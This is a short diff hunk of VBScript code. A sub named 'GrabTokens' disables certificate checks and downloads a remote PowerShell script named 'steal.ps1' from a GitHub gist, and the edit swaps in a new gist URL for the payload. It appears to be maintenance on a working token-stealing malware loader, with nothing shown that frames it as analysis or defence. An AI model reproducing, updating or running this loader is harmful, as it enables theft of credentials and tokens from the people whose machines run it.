@@ -111,7 +111,7 @@ End Sub
 Sub GrabTokens()
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/alexproisgamer-dotcom/c5d82d771d84ba31d053e1459a1c138f/raw/0fcf97c07d1018c6849ef05cffb28ef4961e180e/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/lxgcutey/55fc4d5c52c8b0f8c6ebd18682b8c609/raw/dd076d1461d0c31d734062a88bbd4e62e3dc3523/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Sub
     Dim pc: pc = xh.responseText
